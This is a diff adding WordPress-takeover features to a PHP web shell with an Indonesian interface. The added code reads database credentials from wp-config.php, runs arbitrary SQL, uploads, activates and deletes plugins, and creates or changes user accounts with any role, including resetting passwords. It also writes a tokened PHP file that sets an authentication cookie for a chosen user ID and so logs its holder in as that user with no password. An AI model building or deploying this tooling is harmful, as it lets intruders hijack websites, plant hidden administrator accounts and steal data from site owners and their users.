+        $cmpP = (DIRECTORY_SEPARATOR === '\\') ? strtolower($pathN) : $pathN;
+        $cmpD = (DIRECTORY_SEPARATOR === '\\') ? strtolower($docN) : $docN;
+        if ($cmpP === $cmpD) return $scheme . '://' . $host . '/';
+        if (strpos($cmpP, $cmpD . '/') === 0) return $scheme . '://' . $host . substr($pathN, strlen($docN)) . '/';
+    }
+    return $scheme . '://' . $host . '/';
+}
+
+$wpsx_msg = ''; $wpsx_msg_ok = true;
+$wpsx_login_msg = ''; $wpsx_login_ok = true;
+$wpsx_login_link = '';
+$wpsx_db_msg = ''; $wpsx_db_ok = true;
+$wpsx_q_rows = null; $wpsx_q_sql = '';
+$wpsx_act = isset($_POST['action']) ? (string)$_POST['action'] : '';
+$wpsx_is_wp_act = (strpos($wpsx_act, 'wp_plugin_') === 0 || strpos($wpsx_act, 'wp_login_') === 0 || strpos($wpsx_act, 'wp_user_') === 0 || strpos($wpsx_act, 'wp_db_') === 0);
+$wpsx_root = '';
+$wpsx_cfg = array('dbname' => '', 'dbuser' => '', 'dbpass' => '', 'dbhost' => 'localhost', 'prefix' => 'wp_');
+$wpsx_db = array('ok' => false, 'kind' => '', 'db' => null, 'err' => 'belum konek');
+$wpsx_prefix = 'wp_';
+if ($tab === 'wpplugins' || $tab === 'wplogin' || $tab === 'wpud' || $wpsx_is_wp_act) {
+    $wpsx_req_root = '';
+    if (isset($_POST['wproot'])) $wpsx_req_root = trim((string)$_POST['wproot']);
+    if ($wpsx_req_root === '' && isset($_GET['wproot'])) $wpsx_req_root = trim((string)$_GET['wproot']);
+    if ($wpsx_req_root === '') $wpsx_root = wpsx_wp_auto_root($cwd_real);
+    else {
+        $wpsx_root = wpsx_wp_find_root($wpsx_req_root);
+        if ($wpsx_root === '' && @is_file(rtrim($wpsx_req_root, '/\\') . DIRECTORY_SEPARATOR . 'wp-config.php')) $wpsx_root = @realpath($wpsx_req_root);
+    }
+    if ($wpsx_root !== '') {
+        $wpsx_cfg = wpsx_wp_parse_cfg($wpsx_root);
+        $wpsx_prefix = preg_replace('/[^A-Za-z0-9_]/', '', (string)$wpsx_cfg['prefix']);
+        if ($wpsx_prefix === '') $wpsx_prefix = 'wp_';
+        if ($tab === 'wpplugins' || $tab === 'wplogin' || $tab === 'wpud' || $wpsx_is_wp_act) {
+            $wpsx_db = wpsx_db_connect($wpsx_cfg);
+        }
+    }
+}
+if ($wpsx_is_wp_act) {
+    if ($wpsx_root === '') {
+        $wpsx_msg = 'WordPress root tidak ditemukan. Isi path yang berisi wp-config.php / wp-load.php.';
+        $wpsx_msg_ok = false;
+        if ($wpsx_act === 'wp_login_make') { $wpsx_login_msg = $wpsx_msg; $wpsx_login_ok = false; }
+    } else {
+        $wpsx_plugins_dir = $wpsx_root . DIRECTORY_SEPARATOR . 'wp-content' . DIRECTORY_SEPARATOR . 'plugins';
+        if ($wpsx_act === 'wp_plugin_bulk') {
+            $op = isset($_POST['wp_bulk_op']) ? (string)$_POST['wp_bulk_op'] : '';
+            $rels = array();
+            $single = isset($_POST['wp_single']) ? trim((string)$_POST['wp_single']) : '';
+            if ($single !== '') $rels[] = $single;
+            if (isset($_POST['paths']) && is_array($_POST['paths'])) { foreach ($_POST['paths'] as $pr) $rels[] = (string)$pr; }
+            $rels = array_values(array_unique(array_filter($rels, 'strlen')));
+            if (!in_array($op, array('activate', 'deactivate', 'delete'), true)) {
+                $wpsx_msg = 'Aksi plugin tidak dikenal.'; $wpsx_msg_ok = false;
+            } elseif (!$rels) {
+                $wpsx_msg = 'Tidak ada plugin yang dipilih.'; $wpsx_msg_ok = false;
+            } elseif ($op === 'delete') {
+                $okN = 0; $failN = 0; $fail_names = array();
+                foreach ($rels as $rel) {
+                    $chk = wpsx_plugin_resolve($wpsx_plugins_dir, $rel);
+                    if ($chk === false) { $failN++; continue; }
+                    $full = $chk['full'];
+                    $parts = explode('/', $chk['rel']);
+                    if (count($parts) > 1) {
+                        $pdir = wpsx_plugin_resolve($wpsx_plugins_dir, $parts[0]);
+                        if ($pdir !== false && @is_dir($pdir['full'])) $full = $pdir['full'];
+                    }
+                    $done = @is_dir($full) ? delete_directory($full) : @unlink($full);
+                    if ($done) $okN++; else { $failN++; $fail_names[] = basename($full); }
+                }
+                if ($wpsx_db['ok']) {
+                    $act = wpsx_active_load($wpsx_db, $wpsx_prefix);
+                    if ($act['ok']) {
+                        $new = array();
+                        foreach ($act['list'] as $ap) {
+                            $apn = wpsx_norm_rel($ap);
+                            if ($apn !== '' && wpsx_plugin_resolve($wpsx_plugins_dir, $apn) !== false) $new[] = $apn;
+                        }
+                        if (count($new) !== count($act['list'])) wpsx_option_set($wpsx_db, $wpsx_prefix, 'active_plugins', serialize($new));
+                    }
+                }
+                $wpsx_msg = 'Hapus plugin: ' . $okN . ' ok' . ($failN ? ', ' . $failN . ' gagal' : '') . '.';
+                if ($fail_names) $wpsx_msg .= ' Gagal: ' . implode(', ', array_slice($fail_names, 0, 8));
+                $wpsx_msg_ok = ($okN > 0);
+            } else {
+                $act = wpsx_active_load($wpsx_db, $wpsx_prefix);
+                if (!$act['ok']) {
+                    $wpsx_msg = 'DB error: ' . $act['err']; $wpsx_msg_ok = false;
+                } else {
+                    $list = array();
+                    foreach ($act['list'] as $ap) { $apn = wpsx_norm_rel($ap); if ($apn !== '') $list[] = $apn; }
+                    $okN = 0; $failN = 0; $changed = false;
+                    foreach ($rels as $rel) {
+                        $chk = wpsx_plugin_resolve($wpsx_plugins_dir, $rel);
+                        if ($chk === false) { $failN++; continue; }
+                        $relN = $chk['rel'];
+                        $idx = array_search($relN, $list, true);
+                        if ($op === 'activate') {
+                            if ($idx === false) { $list[] = $relN; $changed = true; }
+                            $okN++;
+                        } else {
+                            if ($idx !== false) { unset($list[$idx]); $list = array_values($list); $changed = true; }
+                            $okN++;
+                        }
+                    }
+                    if ($changed) {
+                        $sv = wpsx_option_set($wpsx_db, $wpsx_prefix, 'active_plugins', serialize($list));
+                        if (!$sv[0]) { $wpsx_msg = 'Gagal simpan active_plugins: ' . $sv[1]; $wpsx_msg_ok = false; }
+                        else { $wpsx_msg = ($op === 'activate' ? 'Plugin diaktifkan' : 'Plugin dinonaktifkan') . ': ' . $okN . ($failN ? ', ' . $failN . ' gagal' : '') . '.'; $wpsx_msg_ok = true; }
+                    } else {
+                        $wpsx_msg = 'Tidak ada perubahan status' . ($failN ? ' (' . $failN . ' gagal)' : '') . '.'; $wpsx_msg_ok = ($failN === 0);
+                    }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_plugin_upload') {
+            if (!@is_dir($wpsx_plugins_dir)) {
+                $wpsx_msg = 'Folder wp-content/plugins tidak ada: ' . $wpsx_plugins_dir; $wpsx_msg_ok = false;
+            } elseif (!isset($_FILES['wp_zip']) || !is_array($_FILES['wp_zip']) || $_FILES['wp_zip']['error'] !== UPLOAD_ERR_OK) {
+                $code = (isset($_FILES['wp_zip']) && is_array($_FILES['wp_zip'])) ? (int)$_FILES['wp_zip']['error'] : 4;
+                $wpsx_msg = 'Upload zip gagal (kode ' . $code . ').'; $wpsx_msg_ok = false;
+            } else {
+                $zr = wpsx_unzip_to($_FILES['wp_zip']['tmp_name'], $wpsx_plugins_dir);
+                if ($zr[0]) { $wpsx_msg = 'Plugin zip ter-extract ke wp-content/plugins.'; $wpsx_msg_ok = true; }
+                else { $wpsx_msg = 'Install zip gagal: ' . $zr[1]; $wpsx_msg_ok = false; }
+                @unlink($_FILES['wp_zip']['tmp_name']);
+            }
+        } elseif ($wpsx_act === 'wp_plugin_slug') {
+            $slug = isset($_POST['wp_slug']) ? trim((string)$_POST['wp_slug']) : '';
+            $slug = preg_replace('#^.*/plugin/#', '', $slug);
+            $slug = preg_replace('/[^A-Za-z0-9._-]/', '', $slug);
+            if ($slug === '') {
+                $wpsx_msg = 'Slug plugin kosong.'; $wpsx_msg_ok = false;
+            } elseif (!@is_dir($wpsx_plugins_dir)) {
+                $wpsx_msg = 'Folder wp-content/plugins tidak ada.'; $wpsx_msg_ok = false;
+            } else {
+                $url = 'https://downloads.wordpress.org/plugin/' . $slug . '.latest-stable.zip';
+                $blob = wpsx_http_get($url, 40);
+                if ($blob === false || strlen($blob) < 100) {
+                    $wpsx_msg = 'Download gagal: ' . h($url); $wpsx_msg_ok = false;
+                } else {
+                    $tmp = sys_get_temp_dir() . '/wpsx_' . bin2hex(random_bytes(5)) . '.zip';
+                    if (@file_put_contents($tmp, $blob) === false) {
+                        $wpsx_msg = 'Gagal tulis file temp.'; $wpsx_msg_ok = false;
+                    } else {
+                        $zr = wpsx_unzip_to($tmp, $wpsx_plugins_dir);
+                        @unlink($tmp);
+                        if ($zr[0]) { $wpsx_msg = 'Plugin "' . h($slug) . '" ter-install dari wordpress.org.'; $wpsx_msg_ok = true; }
+                        else { $wpsx_msg = 'Extract gagal: ' . $zr[1]; $wpsx_msg_ok = false; }
+                    }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_user_add') {
+            if (!$wpsx_db['ok']) {
+                $wpsx_db_msg = 'DB error: ' . $wpsx_db['err']; $wpsx_db_ok = false;
+            } else {
+                $ulogin = isset($_POST['wp_ulogin']) ? trim((string)$_POST['wp_ulogin']) : '';
+                $uemail = isset($_POST['wp_uemail']) ? trim((string)$_POST['wp_uemail']) : '';
+                $upass  = isset($_POST['wp_upass']) ? (string)$_POST['wp_upass'] : '';
+                $urole  = isset($_POST['wp_urole']) ? (string)$_POST['wp_urole'] : 'subscriber';
+                $roles  = wpsx_wp_roles();
+                if (!isset($roles[$urole])) $urole = 'subscriber';
+                $ulogin = preg_replace('/[^A-Za-z0-9_.@-]/', '', $ulogin);
+                if ($ulogin === '' || $uemail === '' || $upass === '') {
+                    $wpsx_db_msg = 'Login, email, dan password wajib diisi.'; $wpsx_db_ok = false;
+                } elseif (!preg_match('/^[^@\s]+@[^@\s]+\.[^@\s]+$/', $uemail)) {
+                    $wpsx_db_msg = 'Format email tidak valid.'; $wpsx_db_ok = false;
+                } else {
+                    $ck = wpsx_db_select($wpsx_db, "SELECT ID FROM `{$wpsx_prefix}users` WHERE user_login='" . wpsx_db_esc($wpsx_db, $ulogin) . "' LIMIT 1");
+                    if (!$ck['ok']) {
+                        $wpsx_db_msg = 'DB error: ' . $ck['err']; $wpsx_db_ok = false;
+                    } elseif (!empty($ck['rows'])) {
+                        $wpsx_db_msg = 'User "' . $ulogin . '" sudah ada.'; $wpsx_db_ok = false;
+                    } else {
+                        $hash = wpsx_wp_hash_password($wpsx_root, $upass);
+                        $nicename = strtolower(preg_replace('/[^A-Za-z0-9_-]+/', '-', $ulogin));
+                        $now = gmdate('Y-m-d H:i:s');
+                        $sql = "INSERT INTO `{$wpsx_prefix}users` (user_login, user_pass, user_nicename, user_email, user_url, user_registered, user_activation_key, user_status, display_name) VALUES ('"
+                            . wpsx_db_esc($wpsx_db, $ulogin) . "','" . wpsx_db_esc($wpsx_db, $hash) . "','" . wpsx_db_esc($wpsx_db, $nicename) . "','" . wpsx_db_esc($wpsx_db, $uemail) . "','','"
+                            . $now . "','',0,'" . wpsx_db_esc($wpsx_db, $ulogin) . "')";
+                        $ins = wpsx_db_exec($wpsx_db, $sql);
+                        if (!$ins[0]) {
+                            $wpsx_db_msg = 'Gagal buat user: ' . $ins[1]; $wpsx_db_ok = false;
+                        } else {
+                            $gid = wpsx_db_select($wpsx_db, "SELECT ID FROM `{$wpsx_prefix}users` WHERE user_login='" . wpsx_db_esc($wpsx_db, $ulogin) . "' ORDER BY ID DESC LIMIT 1");
+                            $uid = ($gid['ok'] && !empty($gid['rows'])) ? (int)$gid['rows'][0]['ID'] : 0;
+                            if ($uid > 0) {
+                                $ckey = wpsx_db_esc($wpsx_db, $wpsx_prefix . 'capabilities');
+                                $lkey = wpsx_db_esc($wpsx_db, $wpsx_prefix . 'user_level');
+                                $cval = wpsx_db_esc($wpsx_db, serialize(array($urole => true)));
+                                wpsx_db_exec($wpsx_db, "INSERT INTO `{$wpsx_prefix}usermeta` (user_id, meta_key, meta_value) VALUES ($uid, '$ckey', '$cval')");
+                                wpsx_db_exec($wpsx_db, "INSERT INTO `{$wpsx_prefix}usermeta` (user_id, meta_key, meta_value) VALUES ($uid, '$lkey', '" . (int)$roles[$urole] . "')");
+                                $wpsx_db_msg = 'User dibuat: #' . $uid . ' ' . $ulogin . ' (' . $urole . ').'; $wpsx_db_ok = true;
+                            } else {
+                                $wpsx_db_msg = 'User dibuat, tapi ID gagal dibaca (cek tabel users).'; $wpsx_db_ok = false;
+                            }
+                        }
+                    }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_user_save') {
+            if (!$wpsx_db['ok']) {
+                $wpsx_db_msg = 'DB error: ' . $wpsx_db['err']; $wpsx_db_ok = false;
+            } else {
+                $uid = isset($_POST['wp_uid']) ? (int)$_POST['wp_uid'] : 0;
+                $uemail = isset($_POST['wp_uemail']) ? trim((string)$_POST['wp_uemail']) : '';
+                $udisplay = isset($_POST['wp_udisplay']) ? trim((string)$_POST['wp_udisplay']) : '';
+                $upass = isset($_POST['wp_upass']) ? (string)$_POST['wp_upass'] : '';
+                $urole = isset($_POST['wp_urole']) ? (string)$_POST['wp_urole'] : '';
+                $roles = wpsx_wp_roles();
+                if ($uid <= 0) {
+                    $wpsx_db_msg = 'User ID tidak valid.'; $wpsx_db_ok = false;
+                } elseif ($uemail !== '' && !preg_match('/^[^@\s]+@[^@\s]+\.[^@\s]+$/', $uemail)) {
+                    $wpsx_db_msg = 'Format email tidak valid.'; $wpsx_db_ok = false;
+                } else {
+                    $sets = array();
+                    if ($uemail !== '') $sets[] = "user_email='" . wpsx_db_esc($wpsx_db, $uemail) . "'";
+                    if ($udisplay !== '') $sets[] = "display_name='" . wpsx_db_esc($wpsx_db, $udisplay) . "'";
+                    if ($upass !== '') $sets[] = "user_pass='" . wpsx_db_esc($wpsx_db, wpsx_wp_hash_password($wpsx_root, $upass)) . "'";
+                    $errs = array();
+                    if ($sets) {
+                        $up = wpsx_db_exec($wpsx_db, "UPDATE `{$wpsx_prefix}users` SET " . implode(', ', $sets) . " WHERE ID=$uid");
+                        if (!$up[0]) $errs[] = $up[1];
+                    }
+                    if (isset($roles[$urole])) {
+                        $ckey = wpsx_db_esc($wpsx_db, $wpsx_prefix . 'capabilities');
+                        $lkey = wpsx_db_esc($wpsx_db, $wpsx_prefix . 'user_level');
+                        $cval = wpsx_db_esc($wpsx_db, serialize(array($urole => true)));
+                        $chk = wpsx_db_select($wpsx_db, "SELECT umeta_id FROM `{$wpsx_prefix}usermeta` WHERE user_id=$uid AND meta_key='$ckey' LIMIT 1");
+                        if ($chk['ok'] && !empty($chk['rows'])) {
+                            $r1 = wpsx_db_exec($wpsx_db, "UPDATE `{$wpsx_prefix}usermeta` SET meta_value='$cval' WHERE user_id=$uid AND meta_key='$ckey'");
+                        } else {
+                            $r1 = wpsx_db_exec($wpsx_db, "INSERT INTO `{$wpsx_prefix}usermeta` (user_id, meta_key, meta_value) VALUES ($uid, '$ckey', '$cval')");
+                        }
+                        if (!$r1[0]) $errs[] = $r1[1];
+                        $lv = (int)$roles[$urole];
+                        $chk2 = wpsx_db_select($wpsx_db, "SELECT umeta_id FROM `{$wpsx_prefix}usermeta` WHERE user_id=$uid AND meta_key='$lkey' LIMIT 1");
+                        if ($chk2['ok'] && !empty($chk2['rows'])) {
+                            wpsx_db_exec($wpsx_db, "UPDATE `{$wpsx_prefix}usermeta` SET meta_value='$lv' WHERE user_id=$uid AND meta_key='$lkey'");
+                        } else {
+                            wpsx_db_exec($wpsx_db, "INSERT INTO `{$wpsx_prefix}usermeta` (user_id, meta_key, meta_value) VALUES ($uid, '$lkey', '$lv')");
+                        }
+                    }
+                    if ($errs) {
+                        $wpsx_db_msg = 'Gagal simpan user: ' . implode('; ', $errs); $wpsx_db_ok = false;
+                    } else {
+                        $wpsx_db_msg = 'User #' . $uid . ' diupdate' . ($upass !== '' ? ' (password diganti)' : '') . ($urole !== '' && isset($roles[$urole]) ? ', role: ' . $urole : '') . '.';
+                        $wpsx_db_ok = true;
+                    }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_user_delete') {
+            if (!$wpsx_db['ok']) {
+                $wpsx_db_msg = 'DB error: ' . $wpsx_db['err']; $wpsx_db_ok = false;
+            } else {
+                $uid = isset($_POST['wp_uid']) ? (int)$_POST['wp_uid'] : 0;
+                if ($uid <= 0) { $wpsx_db_msg = 'User ID tidak valid.'; $wpsx_db_ok = false; }
+                else {
+                    wpsx_db_exec($wpsx_db, "DELETE FROM `{$wpsx_prefix}usermeta` WHERE user_id=$uid");
+                    $d = wpsx_db_exec($wpsx_db, "DELETE FROM `{$wpsx_prefix}users` WHERE ID=$uid");
+                    if ($d[0]) { $wpsx_db_msg = 'User #' . $uid . ' dihapus (users + usermeta).'; $wpsx_db_ok = true; }
+                    else { $wpsx_db_msg = 'Gagal hapus user: ' . $d[1]; $wpsx_db_ok = false; }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_db_query') {
+            if (!$wpsx_db['ok']) {
+                $wpsx_db_msg = 'DB error: ' . $wpsx_db['err']; $wpsx_db_ok = false;
+            } else {
+                $q = isset($_POST['wp_sql']) ? trim((string)$_POST['wp_sql']) : '';
+                $wpsx_q_sql = $q;
+                if ($q === '') {
+                    $wpsx_db_msg = 'Query kosong.'; $wpsx_db_ok = false;
+                } elseif (preg_match('/^\s*(select|show|describe|desc|explain)\b/i', $q)) {
+                    $r = wpsx_db_select($wpsx_db, $q);
+                    if (!$r['ok']) { $wpsx_db_msg = 'Query error: ' . $r['err']; $wpsx_db_ok = false; }
+                    else { $wpsx_q_rows = $r['rows']; $wpsx_db_msg = 'OK: ' . count($r['rows']) . ' baris.'; $wpsx_db_ok = true; }
+                } else {
+                    $r = wpsx_db_exec($wpsx_db, $q);
+                    if (!$r[0]) { $wpsx_db_msg = 'Query error: ' . $r[1]; $wpsx_db_ok = false; }
+                    else {
+                        $aff = ($wpsx_db['kind'] === 'mysqli') ? (int)@$wpsx_db['db']->affected_rows : null;
+                        $wpsx_db_msg = 'Query OK' . ($aff !== null ? ' (' . $aff . ' baris terpengaruh)' : '') . '.';
+                        $wpsx_db_ok = true;
+                    }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_db_row_insert' || $wpsx_act === 'wp_db_row_save' || $wpsx_act === 'wp_db_row_delete') {
+            if (!$wpsx_db['ok']) {
+                $wpsx_db_msg = 'DB error: ' . $wpsx_db['err']; $wpsx_db_ok = false;
+            } else {
+                $tbl = isset($_POST['wp_table']) ? (string)$_POST['wp_table'] : '';
+                $st = wpsx_db_columns($wpsx_db, $tbl);
+                if (!$st['ok']) {
+                    $wpsx_db_msg = 'Tabel tidak valid: ' . $st['err']; $wpsx_db_ok = false;
+                } elseif (!wpsx_db_table_ok($wpsx_db, $tbl)) {
+                    $wpsx_db_msg = 'Tabel tidak ada di database.'; $wpsx_db_ok = false;
+                } else {
+                    $colinfo = array();
+                    foreach ($st['cols'] as $c) $colinfo[(string)$c['Field']] = $c;
+                    if ($wpsx_act === 'wp_db_row_delete' || $wpsx_act === 'wp_db_row_save') {
+                        $pk_col = isset($_POST['wp_pk_col']) ? (string)$_POST['wp_pk_col'] : '';
+                        $pk_val = isset($_POST['wp_pk_val']) ? (string)$_POST['wp_pk_val'] : '';
+                        if ($pk_col === '' || !isset($colinfo[$pk_col])) {
+                            $wpsx_db_msg = 'Kolom primary key tidak valid.'; $wpsx_db_ok = false;
+                        } elseif ($wpsx_act === 'wp_db_row_delete') {
+                            $d = wpsx_db_exec($wpsx_db, "DELETE FROM `$tbl` WHERE `$pk_col`='" . wpsx_db_esc($wpsx_db, $pk_val) . "' LIMIT 1");
+                            if ($d[0]) {
+                                $aff = ($wpsx_db['kind'] === 'mysqli') ? (int)@$wpsx_db['db']->affected_rows : null;
+                                $wpsx_db_msg = 'Baris dihapus' . ($aff !== null ? ' (' . $aff . ' baris)' : '') . ' dari ' . $tbl . '.';
+                                $wpsx_db_ok = true;
+                            } else { $wpsx_db_msg = 'Gagal hapus baris: ' . $d[1]; $wpsx_db_ok = false; }
+                        } else {
+                            $fields = isset($_POST['f']) && is_array($_POST['f']) ? $_POST['f'] : array();
+                            $nulls = isset($_POST['nul']) && is_array($_POST['nul']) ? $_POST['nul'] : array();
+                            $sets = array();
+                            foreach ($fields as $cn => $cv) {
+                                $cn = (string)$cn;
+                                if (!isset($colinfo[$cn])) continue;
+                                if (isset($nulls[$cn])) $sets[] = "`$cn`=NULL";
+                                else $sets[] = "`$cn`='" . wpsx_db_esc($wpsx_db, is_array($cv) ? '' : (string)$cv) . "'";
+                            }
+                            if (!$sets) { $wpsx_db_msg = 'Tidak ada kolom untuk disimpan.'; $wpsx_db_ok = false; }
+                            else {
+                                $u = wpsx_db_exec($wpsx_db, "UPDATE `$tbl` SET " . implode(', ', $sets) . " WHERE `$pk_col`='" . wpsx_db_esc($wpsx_db, $pk_val) . "' LIMIT 1");
+                                if ($u[0]) {
+                                    $aff = ($wpsx_db['kind'] === 'mysqli') ? (int)@$wpsx_db['db']->affected_rows : null;
+                                    $wpsx_db_msg = 'Baris diupdate' . ($aff !== null ? ' (' . $aff . ' baris berubah)' : '') . ' di ' . $tbl . '.';
+                                    $wpsx_db_ok = true;
+                                } else { $wpsx_db_msg = 'Gagal update baris: ' . $u[1]; $wpsx_db_ok = false; }
+                            }
+                        }
+                    } else {
+                        $fields = isset($_POST['f']) && is_array($_POST['f']) ? $_POST['f'] : array();
+                        $nulls = isset($_POST['nul']) && is_array($_POST['nul']) ? $_POST['nul'] : array();
+                        $cols = array(); $vals = array();
+                        foreach ($fields as $cn => $cv) {
+                            $cn = (string)$cn;
+                            if (!isset($colinfo[$cn])) continue;
+                            if (stripos(isset($colinfo[$cn]['Extra']) ? (string)$colinfo[$cn]['Extra'] : '', 'auto_increment') !== false) continue;
+                            $cols[] = "`$cn`";
+                            if (isset($nulls[$cn])) $vals[] = 'NULL';
+                            else $vals[] = "'" . wpsx_db_esc($wpsx_db, is_array($cv) ? '' : (string)$cv) . "'";
+                        }
+                        if (!$cols) { $wpsx_db_msg = 'Tidak ada kolom untuk diisi.'; $wpsx_db_ok = false; }
+                        else {
+                            $ins = wpsx_db_exec($wpsx_db, "INSERT INTO `$tbl` (" . implode(', ', $cols) . ") VALUES (" . implode(', ', $vals) . ")");
+                            if ($ins[0]) {
+                                $last = 0;
+                                if ($wpsx_db['kind'] === 'mysqli') $last = (int)$wpsx_db['db']->insert_id;
+                                $wpsx_db_msg = 'Baris baru ditambahkan ke ' . $tbl . ($last > 0 ? ' (insert_id ' . $last . ')' : '') . '.';
+                                $wpsx_db_ok = true;
+                            } else { $wpsx_db_msg = 'Gagal insert baris: ' . $ins[1]; $wpsx_db_ok = false; }
+                        }
+                    }
+                }
+            }
+        } elseif ($wpsx_act === 'wp_login_make') {
+            $uid = isset($_POST['wp_uid']) ? (int)$_POST['wp_uid'] : 0;
+            if ($uid <= 0) {
+                $wpsx_login_msg = 'User ID tidak valid.'; $wpsx_login_ok = false;
+            } else {
+                $token = bin2hex(random_bytes(16));
+                $fname = 'wp_shell_login_' . bin2hex(random_bytes(4)) . '.php';
+                $fpath = $wpsx_root . DIRECTORY_SEPARATOR . $fname;
+                $tpl = array(
+                    '<?php',
+                    '$t = isset($_GET["t"]) ? (string)$_GET["t"] : "";',
+                    'if ($t !== "__TOKEN__") { header("HTTP/1.1 403 Forbidden"); echo "forbidden"; exit; }',
+                    'require dirname(__FILE__) . "/wp-load.php";',
+                    '$uid = __UID__;',
+                    '$u = get_user_by("id", $uid);',
+                    'if (!$u) { wp_die("user not found"); }',
+                    'wp_set_current_user($uid, $u->user_login);',
+                    'wp_set_auth_cookie($uid, true, is_ssl());',
+                    '@unlink(__FILE__);',
+                    'wp_safe_redirect(admin_url());',
+                    'exit;',
+                );
+                $code = implode("\n", $tpl) . "\n";
+                $code = str_replace(array('__TOKEN__', '__UID__'), array($token, (string)$uid), $code);
+                if (@file_put_contents($fpath, $code) === false) {
+                    $wpsx_login_msg = 'Gagal tulis file login di root WP (tidak writable).'; $wpsx_login_ok = false;
+                } else {
+                    $base = '';
+                    $homeG = wpsx_option_get($wpsx_db, $wpsx_prefix, 'home');
+                    if ($homeG['ok'] && $homeG['found'] && preg_match('#^https?://#i', $homeG['value'])) $base = rtrim($homeG['value'], '/') . '/';
+                    if ($base === '') $base = wpsx_path_url($wpsx_root);
+                    $wpsx_login_link = $base . $fname . '?t=' . $token;
+                    $wpsx_login_msg = 'Link login dibuat (sekali pakai, file otomatis kehapus setelah dipakai): ' . $fname;
+                    $wpsx_login_ok = true;
+                }
+            }
+        } elseif ($wpsx_act === 'wp_login_clean') {
+            $n = 0;
+            foreach ((array)@glob($wpsx_root . DIRECTORY_SEPARATOR . 'wp_shell_login_*.php') as $lf) {
+                if (@is_file($lf) && @unlink($lf)) $n++;
+            }
+            $wpsx_login_msg = 'File login sementara dihapus: ' . $n . '.'; $wpsx_login_ok = true;
+        }
     }
 }
 ?>
@@ -2750,6 +4057,13 @@ if (isset($_POST['action']) && $_POST['action'] === 'hunt_scan') {
 </div>
 <?php endif; ?>
 <?php if ($tab === 'hunt'): ?>
+<?php
+$hs_mode = ($hunt_state && isset($hunt_state['mode'])) ? (string)$hunt_state['mode'] : 'name';
+$hs_pat = ($hunt_state && isset($hunt_state['pattern'])) ? (string)$hunt_state['pattern'] : '';
+$hs_ext = ($hunt_state && array_key_exists('ext', $hunt_state)) ? (string)$hunt_state['ext'] : 'php';
+$hs_skip = $hunt_state ? !empty($hunt_state['skip']) : true;
+$hs_hidden = $hunt_state ? !empty($hunt_state['hidden']) : false;
+?>
 <div class="box">
     <div class="name">Search &amp; Hunt</div>
     <div class="muted" style="margin-bottom:10px;">
@@ -2758,24 +4072,29 @@ if (isset($_POST['action']) && $_POST['action'] === 'hunt_scan') {
     <?php if ($hunt_error !== ''): ?>
         <div class="msg" style="color:#ff9da7;"><?php echo $hunt_error; ?></div>
     <?php endif; ?>
+    <?php if (!empty($hunt_notice)): ?>
+        <div class="msg" style="color:<?php echo $hunt_notice_ok ? '#7ee787' : '#ff9da7'; ?>;"><?php echo h($hunt_notice); ?></div>
+    <?php endif; ?>
     <form method="post">
         <input type="hidden" name="action" value="hunt_scan">
         <div class="form-grid">
             <div class="full"><div class="muted" style="margin-bottom:4px;">Root directory:</div>
                 <input type="text" name="hroot" value="<?php echo h($hunt_state ? $hunt_state['root'] : $cwd_real); ?>" autocomplete="off"></div>
             <div><div class="muted" style="margin-bottom:4px;">Mode:</div>
-                <select name="hmode" style="width:100%;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px;border-radius:6px;">
-                    <option value="name">Nama file</option>
-                    <option value="content">Isi file</option>
-                    <option value="recent">Terbaru (mtime)</option>
-                    <option value="hunter">Hunter (shell)</option>
+                <select name="hmode" style="width:100%;background:#0f1117;color:#e6edf3;border:1px solid #30363d;padding:7px 28px 7px 9px;border-radius:6px;">
+                    <option value="name"<?php echo $hs_mode === 'name' ? ' selected' : ''; ?>>Nama file</option>
+                    <option value="content"<?php echo $hs_mode === 'content' ? ' selected' : ''; ?>>Isi file</option>
+                    <option value="recent"<?php echo $hs_mode === 'recent' ? ' selected' : ''; ?>>Terbaru (mtime)</option>
+                    <option value="hunter"<?php echo $hs_mode === 'hunter' ? ' selected' : ''; ?>>Hunter (shell)</option>
                 </select></div>
             <div><div class="muted" style="margin-bottom:4px;">Pattern / keyword:</div>
-                <input type="text" name="hpattern" autocomplete="off" placeholder="mis: config / password / eval"></div>
+                <input type="text" name="hpattern" value="<?php echo h($hs_pat); ?>" autocomplete="off" placeholder="mis: config / password / eval"></div>
             <div><div class="muted" style="margin-bottom:4px;">Ext (pisah koma, kosong = semua):</div>
-                <input type="text" name="hext" value="php" autocomplete="off"></div>
-            <div style="display:flex;align-items:center;gap:6px;margin-top:18px;">
-                <input type="checkbox" name="hskip" value="1" checked> <span class="muted">skip node_modules/vendor/.git/cache</span></div>
+                <input type="text" name="hext" value="<?php echo h($hs_ext); ?>" autocomplete="off"></div>
+            <div class="full" style="display:flex;align-items:center;gap:16px;flex-wrap:wrap;margin-top:6px;">
+                <label style="display:flex;align-items:center;gap:6px;"><input type="checkbox" name="hskip" value="1"<?php echo $hs_skip ? ' checked' : ''; ?>> <span class="muted">skip node_modules/vendor/.git/cache</span></label>
+                <label style="display:flex;align-items:center;gap:6px;"><input type="checkbox" name="hhidden" value="1"<?php echo $hs_hidden ? ' checked' : ''; ?>> <span class="muted">cari hidden file (berawalan .)</span></label>
+            </div>
         </div>
         <div style="margin-top:10px;"><input type="submit" class="btn btn-green" value="Scan"></div>
     </form>
@@ -2787,36 +4106,80 @@ if (isset($_POST['action']) && $_POST['action'] === 'hunt_scan') {
         <?php echo (int)$hunt_state['scanned']; ?> file dipindai ·
         <?php echo h($hunt_state['elapsed']); ?>s<?php echo $hunt_state['truncated'] ? ' · <span style="color:#e3b341;">dipotong (budget/limit)</span>' : ''; ?>
         <?php if (!empty($hunt_state['rows'])): ?>
-            <button type="button" class="btn" style="margin-left:8px;" onclick="widCopyText(this, <?php echo h(json_encode(implode("\n", array_map(function ($x) { return $x['path']; }, $hunt_state['rows'])))); ?>, 'tersalin')">Salin semua path</button>
+            <button type="button" class="btn" style="margin-left:8px;" onclick="widCopyText(this, <?php echo h(json_encode(implode("\n", array_map('rct52_row_path', $hunt_state['rows'])))); ?>, 'tersalin')">Salin semua path</button>
         <?php endif; ?>
     </div>
-    <table>
-        <thead><tr><th>File</th><th>Size</th><th>Modified</th><th>Match</th><th>Aksi</th></tr></thead>
-        <tbody>
